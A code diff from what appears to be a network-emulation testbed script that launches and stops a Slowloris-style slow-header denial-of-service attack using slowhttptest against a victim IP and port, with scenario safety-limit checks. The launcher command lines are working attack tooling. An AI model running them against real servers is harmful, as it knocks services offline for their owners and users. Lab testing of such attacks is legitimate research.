@@ -27,29 +27,34 @@ def validate_scenario(scenario):
 
     print("[*] Scenario passed safety limits verification.")
 
-def start_slowloris_attack(attacker_host, victim_ip, target_port, scenario):
+def start_slowhttptest_attack(attacker_host, victim_ip, target_port, scenario, log_prefix="/tmp/slowhttptest_attack"):
     validate_scenario(scenario)
 
     num_connections = scenario.get("num_connections", 150)
     header_interval = scenario.get("header_interval", 10)
+    duration = scenario.get("duration", MAX_DURATION)
+    target_url = f"http://{victim_ip}:{target_port}/"
 
-    print(f"[*] Starting Slowloris -> Target: {victim_ip}:{target_port}, "
-          f"Connections: {num_connections}, Header interval: {header_interval}s")
+    print(f"[*] Starting slowhttptest (slow headers / Slowloris mode) -> Target: {target_url}, "
+          f"Connections: {num_connections}, Header interval: {header_interval}s, Duration: {duration}s")
 
     attacker_host.cmd(
-        f'slowloris {victim_ip} -p {target_port} -s {num_connections} '
-        f'--sleeptime {header_interval} > /tmp/slowloris_attack.log 2>&1 &'
+        f'slowhttptest -H -u {target_url} -c {num_connections} -i {header_interval} '
+        f'-l {duration} -r {num_connections} -g -o {log_prefix} '
+        f'> {log_prefix}.log 2>&1 &'
     )
     time.sleep(1)
-    pid = attacker_host.cmd("pgrep -o -f 'slowloris'").strip().split('\n')[0]
+    pid = attacker_host.cmd("pgrep -o -f 'slowhttptest'").strip().split('\n')[0]
 
     if not pid:
-        raise RuntimeError("[!] Failed to start slowloris (no PID found)")
+        raise RuntimeError("[!] Failed to start slowhttptest (no PID found)")
 
-    print(f"[*] Slowloris running with PID {pid}")
+    print(f"[*] slowhttptest running with PID {pid}")
     return pid
 
-def stop_slowloris_attack(attacker_host, pid):
+def stop_slowhttptest_attack(attacker_host, pid):
     if pid:
         attacker_host.cmd(f'kill {pid} 2>/dev/null')
-        print(f"[*] Slowloris (PID {pid}) stopped.")
+        time.sleep(0.5)
+        attacker_host.cmd("pkill -9 -f 'slowhttptest' 2>/dev/null")
+        print(f"[*] slowhttptest (PID {pid}) stopped.")
